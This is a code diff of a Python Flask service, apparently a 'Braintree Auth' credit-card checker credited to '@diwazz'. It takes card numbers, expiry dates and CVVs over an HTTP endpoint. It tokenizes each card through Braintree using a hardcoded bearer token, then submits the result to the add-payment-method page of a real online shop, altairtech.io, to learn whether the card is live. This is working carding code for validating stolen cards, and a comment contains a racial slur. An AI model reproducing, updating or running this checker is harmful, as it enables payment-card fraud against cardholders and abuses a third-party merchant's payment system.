@@ -1,10 +1,12 @@
 from flask import Flask, request, jsonify
 import requests
 import re
+import random
+import string
 
 app = Flask(__name__)
 
-# --- Braintree Auth - Full Advanced Checking Logic (New Method) ---
+# --- Braintree Auth - By @diwazz
 def braintree_full_check(cc, mm, yy, cvv):
     session = requests.Session()
     session.headers.update({
@@ -15,40 +17,45 @@ def braintree_full_check(cc, mm, yy, cvv):
         yy = yy[-2:]
 
     try:
-        # === Step 1: Get Payment Nonce using the new TokenizeCreditCard method ===
+        #Update This
         graphql_headers = {
             'accept': '*/*',
-            'authorization': 'Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJFUzI1NiIsImtpZCI6IjIwMTgwNDI2MTYtcHJvZHVjdGlvbiIsImlzcyI6Imh0dHBzOi8vYXBpLmJyYWludHJlZWdhdGV3YXkuY29tIn0.eyJleHAiOjE3NTk1NTAxNzUsImp0aSI6IjM3M2VjOGQ1LTMxMzEtNDBhYS05NzFlLTQxNTM5MmNkN2FiZiIsInN1YiI6Ijg1Zmh2amhocTZqMnhoazgiLCJpc3MiOiJodHRwczovL2FwaS5icmFpbnRyZWVnYXRld2F5LmNvbSIsIm1lcmNoYW50Ijp7InB1YmxpY19pZCI6Ijg1Zmh2amhocTZqMnhoazgiLCJ2ZXJpZnlfY2FyZF9ieV9kZWZhdWx0Ijp0cnVlLCJ2ZXJpZnlfd2FsbGV0X2J5X2RlZmF1bHQiOmZhbHNlfSwicmlnaHRzIjpbIm1hbmFnZV92YXVsdCJdLCJzY29wZSI6WyJCcmFpbnRyZWU6VmF1bHQiLCJCcmFpbnRyZWU6Q2xpZW50U0RLIl0sIm9wdGlvbnMiOnt9fQ.qkEHNipXBchl8xjidyqyGihNP0rnwVWr-7yYM_CEDphT1ewsLC1pi2b6G_9kUgOshdP1HzTdBt7ijMEixhibqA',
-            'braintree-version': '2018-05-10', 'content-type': 'application/json', 'origin': 'https://assets.braintreegateway.com',
+            'authorization': 'Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJFUzI1NiIsImtpZCI6IjIwMTgwNDI2MTYtcHJvZHVjdGlvbiIsImlzcyI6Imh0dHBzOi8vYXBpLmJyYWludHJlZWdhdGV3YXkuY29tIn0.eyJleHAiOjE3NTk1NDI5ODMsImp0aSI6ImU3ZjdkY2UyLTA3NmEtNDJjNC1hYWJkLTQ0MWFkNWQ1OGQyNyIsInN1YiI6Ijg1Zmh2amhocTZqMnhoazgiLCJpc3MiOiJodHRwczovL2FwaS5icmFpbnRyZWVnYXRld2F5LmNvbSIsIm1lcmNoYW50Ijp7InB1YmxpY19pZCI6Ijg1Zmh2amhocTZqMnhoazgiLCJ2ZXJpZnlfY2FyZF9ieV9kZWZhdWx0Ijp0cnVlLCJ2ZXJpZnlfd2FsbGV0X2J5X2RlZmF1bHQiOmZhbHNlfSwicmlnaHRzIjpbIm1hbmFnZV92YXVsdCJdLCJzY29wZSI6WyJCcmFpbnRyZWU6VmF1bHQiLCJCcmFpbnRyZWU6Q2xpZW50U0RLIl0sIm9wdGlvbnMiOnt9fQ.JTVeTftcu7HlJFES4n1SQ506W2D8FvhkiA7D_bibDHXsNtGzaioVwDd-EtoVr17P2kMs79ZyVfdAO3S2g0Hcwg',
+            'braintree-version': '2018-05-10', 'content-type': 'application/json', 'origin': 'https://altairtech.io',
         }
         graphql_json_data = {
-            'clientSdkMetadata': {'sessionId': '234e1f44-db37-4aa5-998c-0a563f9e2424'},
-            'query': 'mutation TokenizeCreditCard($input: TokenizeCreditCardInput!) { tokenizeCreditCard(input: $input) { token } }',
-            'variables': {
-                'input': {
-                    'creditCard': {'number': cc, 'expirationMonth': mm, 'expirationYear': yy, 'cvv': cvv},
-                },
-            },
-            'operationName': 'TokenizeCreditCard',
+            'clientSdkMetadata': {'source': 'client', 'integration': 'custom', 'sessionId': '9005fad8-c1f4-474a-9777-a0379f6e57a0'},
+            'query': 'query ClientConfiguration { clientConfiguration { braintreeApi { accessToken } } }',
+            'operationName': 'ClientConfiguration',
         }
-        
         graphql_response = session.post('https://payments.braintree-api.com/graphql', headers=graphql_headers, json=graphql_json_data)
-        response_data = graphql_response.json()
+        braintree_client_token = graphql_response.json()['data']['clientConfiguration']['braintreeApi']['accessToken']
 
-        if 'errors' in response_data:
-            error_message = response_data['errors'][0]['message']
+        #Update This 
+        nonce_headers = {
+            'Accept': 'application/json', 'Braintree-Version': '2018-05-10', 'Content-Type': 'application/json',
+        }
+        nonce_data = {
+            "creditCard": {"number": cc, "expirationMonth": mm, "expirationYear": yy, "cvv": cvv},
+            "_meta": {"integration": "custom", "source": "client"},
+            "authorizationFingerprint": braintree_client_token,
+        }
+        nonce_response = session.post('https://api.braintreegateway.com/merchants/85fhvjhhq6j2xhk8/client_api/v1/payment_methods/credit_cards', json=nonce_data)
+        
+        if nonce_response.status_code != 201:
+            error_message = nonce_response.json().get('error', {}).get('message', 'Card details rejected by Braintree.')
             return {"status": "Declined", "response": error_message}
         
-        payment_nonce = response_data['data']['tokenizeCreditCard']['token']
+        payment_nonce = nonce_response.json()['creditCards'][0]['nonce']
 
-        # === Step 2: Get a valid session and site nonce from altairtech.io ===
+        #update this
         login_page_res = session.get('https://altairtech.io/account/add-payment-method/')
         site_nonce_match = re.search(r'name="woocommerce-add-payment-method-nonce" value="([^"]+)"', login_page_res.text)
         if not site_nonce_match:
             return {"status": "Declined", "response": "Could not get website nonce."}
         site_nonce = site_nonce_match.group(1)
 
-        # === Step 3: Submit the Braintree nonce and site nonce to the website ===
+        #update 
         site_data = {
             'payment_method': 'braintree_credit_card',
             'wc_braintree_credit_card_payment_nonce': payment_nonce,
@@ -57,7 +64,7 @@ def braintree_full_check(cc, mm, yy, cvv):
         }
         final_response = session.post('https://altairtech.io/account/add-payment-method/', data=site_data)
         
-        # === Step 4: Parse the final HTML response for the status message ===
+        #Do Not Update This @diwazz
         html_text = final_response.text
         pattern = r'Status code\s*([^<]+)\s*</li>'
         match = re.search(pattern, html_text)
@@ -80,7 +87,7 @@ def get_bin_info(bin_number):
     except Exception:
         return {}
 
-# --- API Endpoint for Braintree ---
+#Api Payload For Nigaas Braintree 
 @app.route('/braintree', methods=['GET'])
 def braintree_endpoint():
     card_str = request.args.get('card')
@@ -105,6 +112,11 @@ def braintree_endpoint():
         }
     }
     return jsonify(final_result)
+
+if __name__ == '__main__':
+    app.run(host='0.0.0.0', port=10000)
+    
+    #All Credits Goes To : @diwazz ✅
 
 if __name__ == '__main__':
     app.run(host='0.0.0.0', port=10000)
